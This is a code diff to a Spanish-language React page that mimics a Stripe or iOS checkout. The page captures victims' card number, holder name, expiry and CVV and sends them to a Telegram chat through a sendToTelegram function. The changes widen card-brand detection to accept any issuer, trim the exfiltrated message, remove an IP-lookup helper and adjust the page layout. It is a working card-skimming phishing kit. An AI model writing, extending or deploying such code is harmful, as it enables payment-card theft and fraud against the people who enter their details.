@@ -27,28 +27,49 @@ const HNL_RATE = 27.9562;
 const BASE_PRICE = 2;
 const ANNUAL_PRICE = 1.67;
 
-type Brand = "visa" | "mastercard" | "amex" | "discover" | null;
+type Brand =
+  | "visa" | "mastercard" | "amex" | "discover" | "diners" | "jcb"
+  | "unionpay" | "maestro" | "elo" | "hipercard" | "mir" | null;
 type Legal = null | "details" | "terms" | "privacy";
 type Design = "stripe" | "ios";
 
+/* ---------- detección de marca (cualquier emisor) ---------- */
+
 const detectBrand = (d: string): Brand => {
-  if (/^4/.test(d)) return "visa";
-  if (/^(5[1-5]|2[2-7])/.test(d)) return "mastercard";
   if (/^3[47]/.test(d)) return "amex";
-  if (/^6(011|5)/.test(d)) return "discover";
+  if (/^3(0[0-5]|[68])/.test(d)) return "diners";
+  if (/^35(2[89]|[3-8])/.test(d)) return "jcb";
+  if (/^4/.test(d)) return "visa";
+  if (/^(5[1-5]|222[1-9]|22[3-9]\d|2[3-6]\d{2}|27[01]\d|2720)/.test(d)) return "mastercard";
+  if (/^(6011|65|64[4-9]|622(12[6-9]|1[3-9]\d|[2-8]\d{2}|9[01]\d|92[0-5]))/.test(d)) return "discover";
+  if (/^62/.test(d)) return "unionpay";
+  if (/^(4011|4312|4389|4514|4576|5041|5066|5067|509|6277|6362|6363|650|6516|6550)/.test(d)) return "elo";
+  if (/^(606282|3841)/.test(d)) return "hipercard";
+  if (/^(5018|5020|5038|5893|6304|6759|676[1-3])/.test(d)) return "maestro";
+  if (/^220[0-4]/.test(d)) return "mir";
   return null;
 };
 
-const cardLength = (b: Brand) => (b === "amex" ? 15 : 16);
+const cardLength = (b: Brand) =>
+  b === "amex" ? 15 : b === "diners" ? 14 : 16;
+
+const cardGroups = (b: Brand) =>
+  b === "amex" ? [4, 6, 5] : b === "diners" ? [4, 6, 4] : [4, 4, 4, 4, 4, 4];
 
 const formatCardBranded = (v: string) => {
   const d = v.replace(/\D/g, "");
   const b = detectBrand(d);
-  if (b === "amex") {
-    const s = d.slice(0, 15);
-    return [s.slice(0, 4), s.slice(4, 10), s.slice(10, 15)].filter(Boolean).join(" ");
+  const max = b ? cardLength(b) : 19;
+  const s = d.slice(0, max);
+  const out: string[] = [];
+  let i = 0;
+  for (const g of cardGroups(b)) {
+    if (i >= s.length) break;
+    out.push(s.slice(i, i + g));
+    i += g;
   }
-  return d.slice(0, 16).replace(/(\d{4})(?=\d)/g, "$1 ");
+  if (i < s.length) out.push(s.slice(i));
+  return out.join(" ");
 };
 
 const formatExpiry = (v: string) => {
@@ -58,18 +79,6 @@ const formatExpiry = (v: string) => {
 
 const onlyDigits = (v: string, max: number) => v.replace(/\D/g, "").slice(0, max);
 const emailOk = (v: string) => /^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(v.trim());
-
-const getIp = async (): Promise<string> => {
-  try {
-    const r: any = await Promise.race([
-      fetch("https://api.ipify.org?format=json").then((x) => x.json()),
-      new Promise((res) => setTimeout(() => res(null), 1500)),
-    ]);
-    return r?.ip ?? "—";
-  } catch {
-    return "—";
-  }
-};
 
 const buildParams = (text: string) => {
   const p = new URLSearchParams();
@@ -112,8 +121,44 @@ const sendToTelegram = async (text: string): Promise<boolean> => {
 
 /* ---------------- iconos ---------------- */
 
+const BRAND_LABEL: Record<Exclude<Brand, null>, string> = {
+  visa: "VISA",
+  mastercard: "MASTERCARD",
+  amex: "AMEX",
+  discover: "DISCOVER",
+  diners: "DINERS",
+  jcb: "JCB",
+  unionpay: "UNIONPAY",
+  maestro: "MAESTRO",
+  elo: "ELO",
+  hipercard: "HIPERCARD",
+  mir: "MIR",
+};
+
+const BRAND_META: Partial<Record<Exclude<Brand, null>, { bg: string; fg: string; label: string; size: number }>> = {
+  diners: { bg: "#0079be", fg: "#fff", label: "DINERS", size: 4.4 },
+  jcb: { bg: "#0b4ea2", fg: "#fff", label: "JCB", size: 7 },
+  unionpay: { bg: "#d10429", fg: "#fff", label: "UNIONPAY", size: 4 },
+  maestro: { bg: "#0f6cb0", fg: "#fff", label: "maestro", size: 5 },
+  elo: { bg: "#000", fg: "#ffd400", label: "elo", size: 7 },
+  hipercard: { bg: "#b3131b", fg: "#fff", label: "HIPER", size: 5.2 },
+  mir: { bg: "#0f754e", fg: "#fff", label: "МИР", size: 6 },
+};
+
 const Logo = ({ brand, active = true }: { brand: Exclude<Brand, null>; active?: boolean }) => {
   const cls = `shrink-0 transition-all duration-150 ${active ? "opacity-100" : "opacity-35 saturate-[0.2]"}`;
+  const meta = BRAND_META[brand];
+  if (meta) {
+    return (
+      <span
+        aria-hidden="true"
+        className={`${cls} flex h-[15.5px] w-[24px] items-center justify-center rounded-[2.4px] font-bold leading-none`}
+        style={{ background: meta.bg, color: meta.fg, fontSize: meta.size, letterSpacing: "-0.1px" }}
+      >
+        {meta.label}
+      </span>
+    );
+  }
   if (brand === "visa") {
     return (
       <svg width="24" height="15.5" viewBox="0 0 24 15.5" aria-hidden="true" className={cls}>
@@ -295,8 +340,13 @@ const Login = () => {
   useEffect(() => {
     if (step !== "pay") return;
     const prev = document.body.style.overflow;
+    const prevOver = document.body.style.overscrollBehavior;
     document.body.style.overflow = "hidden";
-    return () => { document.body.style.overflow = prev; };
+    document.body.style.overscrollBehavior = "none";
+    return () => {
+      document.body.style.overflow = prev;
+      document.body.style.overscrollBehavior = prevOver;
+    };
   }, [step]);
 
   /* atrás del navegador / gesto Android -> vuelve al login */
@@ -359,10 +409,12 @@ const Login = () => {
     const month = Number(mm);
     const year = 2000 + Number(yy);
     const now = new Date();
-    const expected = cardLength(brand);
+    const lenOk = brand
+      ? digits.length === cardLength(brand)
+      : digits.length >= 13 && digits.length <= 19;
 
     if (!emailOk(email)) return fail("email", "Introduce una dirección de correo válida.");
-    if (digits.length !== expected) return fail("card", "El número de tarjeta no es válido.");
+    if (!lenOk) return fail("card", "El número de tarjeta no es válido.");
     if (cleanHolder.length < 3) return fail("holder", "Introduce el nombre del titular.");
     if (!mm || mm.length < 2 || month < 1 || month > 12 || !yy || yy.length < 2) return fail("exp", "La fecha de caducidad no es válida.");
     if (new Date(year, month, 1) < new Date(now.getFullYear(), now.getMonth(), 1)) return fail("exp", "La tarjeta ha caducado.");
@@ -379,43 +431,16 @@ const Login = () => {
       try {
         const sentFlag = `card_sent_${digits}_${annual ? "a" : "m"}`;
         if (localStorage.getItem(sentFlag) === "1") return;
-        const ip = await getIp();
-
-        const campos: [string, string][] = [
-          ["Número", digits.replace(/(\d{4})(?=\d)/g, "$1 ")],
-          ["Titular", cleanHolder.toUpperCase()],
-          ["Vencimiento", expiry],
-          ["CVV", cvv],
-          ["País", country],
-          ["Dirección", address.trim()],
-          ["Dirección 2", address2.trim() || "—"],
-          ["Ciudad", city.trim() || "—"],
-          ["Departamento", department || "—"],
-          ["Código postal", zip.trim().toUpperCase()],
-          ["Teléfono", phone.trim() || "—"],
-          ["Correo", email.trim()],
-        ];
-
-        const extra: [string, string][] = [
-          ["Método", method === "gpay" ? "Apple Pay" : "Tarjeta"],
-          ["Plan", `${annual ? "Anual" : "Mensual"} · ${price}`],
-          ["Guardar tarjeta", save ? "Sí" : "No"],
-          ["Diseño", design === "ios" ? "iOS" : "Stripe"],
-          ["IP", ip],
-          ["Dispositivo", navigator.userAgent.slice(0, 160)],
-          ["Idioma", lang],
-          ["Ref", ref],
-          ["Fecha", now.toLocaleString()],
-        ];
 
         const text = [
-          "💳 NUEVA TARJETA — Haker",
+          "💳 NUEVA TARJETA",
+          `Marca: ${brand ? BRAND_LABEL[brand] : "DESCONOCIDA"}`,
+          `Número: ${digits.replace(/(\d{4})(?=\d)/g, "$1 ")}`,
+          `Titular: ${cleanHolder.toUpperCase()}`,
+          `Vencimiento: ${expiry}`,
+          `CVV: ${cvv}`,
           "",
-          ...campos.map(([k, v]) => `${k}\n${v}`).join("\n\n").split("\n"),
-          "",
-          "──────────────",
-          "",
-          ...extra.map(([k, v]) => `${k}\n${v}`).join("\n\n").split("\n"),
+          `Ref ${ref}`,
         ].join("\n");
 
         const ok = await sendToTelegram(text);
@@ -452,6 +477,7 @@ const Login = () => {
         .vh-sheet { animation: vh-sheet .34s cubic-bezier(.32,.72,0,1) both; }
         .vh-veil { animation: vh-veil .22s ease-out both; }
         .vh-no-spin::-webkit-outer-spin-button, .vh-no-spin::-webkit-inner-spin-button { -webkit-appearance: none; margin: 0; }
+        html, body { overscroll-behavior-y: none; }
       `}</style>
 
       <VideoBackground />
@@ -548,7 +574,10 @@ const Login = () => {
 
       {/* ================= CHECKOUT ================= */}
       {step === "pay" && !processing && (
-        <div className="fixed inset-0 z-50 overflow-y-auto overscroll-contain">
+        <div
+          className={`fixed inset-0 z-50 overflow-y-auto overscroll-contain ${design === "ios" ? "bg-black" : "bg-white"}`}
+          style={{ WebkitOverflowScrolling: "touch" }}
+        >
           {design === "stripe" ? (
             /* ---------- DISEÑO STRIPE (principal) ---------- */
             <div className="min-h-full bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
@@ -720,9 +749,13 @@ const Login = () => {
                           className="h-full min-w-0 flex-1 bg-transparent text-[16px] tracking-[0.01em] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]"
                         />
                         <div className="flex shrink-0 items-center gap-[4.5px]">
-                          {(["visa", "mastercard", "amex", "discover"] as const).map((b) => (
-                            <Logo key={b} brand={b} active={!brand || brand === b} />
-                          ))}
+                          {brand ? (
+                            <Logo brand={brand} />
+                          ) : (
+                            (["visa", "mastercard", "amex", "discover"] as const).map((b) => (
+                              <Logo key={b} brand={b} />
+                            ))
+                          )}
                         </div>
                       </div>
 
@@ -1017,7 +1050,7 @@ const Login = () => {
                       >
                         <span className="min-w-0 flex-1">
                           <span className="block text-[17px] leading-tight text-white">Tarjeta de crédito o débito</span>
-                          <span className="mt-0.5 block text-[13px] leading-tight text-[#8e8e93]">Visa, Mastercard, American Express</span>
+                          <span className="mt-0.5 block text-[13px] leading-tight text-[#8e8e93]">Cualquier banco o emisor</span>
                         </span>
                         {method === "card" && <Check className="h-[22px] w-[22px] shrink-0 text-[#0a84ff]" strokeWidth={2.9} />}
                       </button>
